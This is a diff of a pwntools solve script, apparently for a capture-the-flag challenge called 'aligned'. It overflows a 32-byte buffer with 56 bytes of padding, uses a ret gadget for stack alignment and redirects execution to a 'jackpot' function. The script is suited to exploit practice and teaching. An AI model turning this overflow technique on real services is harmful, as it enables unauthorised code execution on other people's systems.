@@ -1,29 +1,71 @@
 #!/usr/bin/env python3
-import sys
 from pwn import *
 
-context.log_level = "info"
-context.binary = exe = ELF("./aligned")
+exe = ELF("./aligned")
+context.binary = exe
 
-io = process("./aligned") if len(sys.argv) > 1 and sys.argv[1] == "local" \
-    else remote(sys.argv[1] if len(sys.argv) > 1 else "localhost",
-                int(sys.argv[2]) if len(sys.argv) > 2 else 13372)
+# Usage examples:
+#   ./solve.py                → remote (default)
+#   ./solve.py LOCAL          → local process
+#   ./solve.py LOCAL GDB      → local + gdb attach
 
-io.recvuntil(b"Bring a lucky charm: ")
 
-ret = next(exe.search(asm("ret")))
-jackpot = exe.symbols["jackpot"]
+def conn():
+    if args.LOCAL:
+        r = process([exe.path])
+        if args.GDB:
+            gdb.attach(r, gdbscript=gdbscript)
+    else:
+        r = remote("addr", 1337)
+    return r
 
-payload = b"A" * 56       # charm[32] + padding to saved RIP
-payload += p64(ret)        # stack alignment
-payload += p64(jackpot)    # ret2win
-io.send(payload)
 
-io.recvuntil(b"Place your bet: ")
-io.sendline(b"1")
+gdbscript = """
+# Examples:
+# b *main
+# b *main+0x123
+# ni
+# c
+continue
+""".strip()
 
-io.recvuntil(b"Pick a number")
-io.sendline(b"1")
+# Shortcuts (after io = conn())
+s = lambda x: io.send(x)  # send raw bytes
+sl = lambda x: io.sendline(x)  # send + \n
+sa = lambda x, y: io.sendafter(x, y)  # wait for x → send y
+sla = lambda x, y: io.sendlineafter(x, y)  # wait for x → sendline y
+ru = lambda x: io.recvuntil(x)  # recv until x (include x)
+rv = lambda n: io.recv(n)  # recv exactly n bytes
+rl = lambda: io.recvline()  # recv until \n
+ra = lambda: io.recvall()  # recv everything left
 
-print(io.recvall(timeout=5).decode(errors="replace"))
-io.close()
+io = None
+
+
+def main():
+    global io
+    io = conn()
+
+    # ────── exploit starts here ──────
+    ru(b"Bring a lucky charm: ")
+
+    rop = ROP(exe)
+    ret = rop.ret.address      # stack alignment gadget
+    jackpot = exe.symbols["jackpot"]
+
+    payload = b"A" * 56        # charm[32] + padding to saved RIP
+    payload += p64(ret)        # stack alignment
+    payload += p64(jackpot)    # ret2win
+    s(payload)
+
+    ru(b"Place your bet: ")
+    sl(b"1")
+
+    ru(b"Pick a number")
+    sl(b"1")
+
+    io.interactive()
+
+
+if __name__ == "__main__":
+    main()
